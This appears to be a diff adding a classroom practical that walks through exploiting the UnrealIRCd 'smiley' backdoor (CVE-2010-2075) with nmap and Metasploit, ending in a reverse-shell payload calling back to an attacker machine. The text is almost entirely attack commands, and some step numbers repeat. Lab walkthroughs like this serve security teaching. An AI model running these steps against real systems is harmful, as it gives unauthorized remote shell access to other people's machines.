@@ -1,0 +1,21 @@
+Practical 1:
+Exploiting Linux or Unix OS using unreal irc software binded to port 6667 using smiley backdoor vulnerability
+
+
+1. sudo msfconsole
+2. ping -c 3 taregtip
+3. sudo nmap -p6667 -sV targetip
+4. sudo nmap -O targetip
+5. visit cvedetails.com and search for unrealirc in firefox browser
+3. come back to msfconsole and execute
+search CVE-2010-2075
+4. use exploit/unix/irc/unreal_ircd_3281_backdoor
+5. show options
+6. set RHOSTS targetip
+7. show payloads
+8. set payload cmd/unix/reverse
+9. sudo ifconfig eth0
+10. set LHOST kalilinuxip (attackerip)
+11. exploit
+
+
